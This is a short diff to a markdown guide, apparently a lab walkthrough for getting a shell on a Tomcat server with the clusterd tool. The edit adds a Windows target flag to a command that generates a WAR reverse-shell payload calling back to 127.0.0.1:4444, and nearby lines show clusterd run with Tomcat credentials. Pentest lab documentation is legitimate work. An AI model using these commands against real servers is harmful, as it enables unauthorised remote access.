@@ -29,7 +29,7 @@ sudo python clusterd.py -o linux -i localhost -p 8080 -a tomcat --usr-auth tomca
 Note that in the above, `shell3.war` was generated using the clusterd command:
 
 ```
-sudo python clusterd.py -a tomcat --gen-payload 127.0.0.1:4444
+sudo python clusterd.py -o windows -a tomcat --gen-payload 127.0.0.1:4444
 ```
 
 ## Manually getting a shell
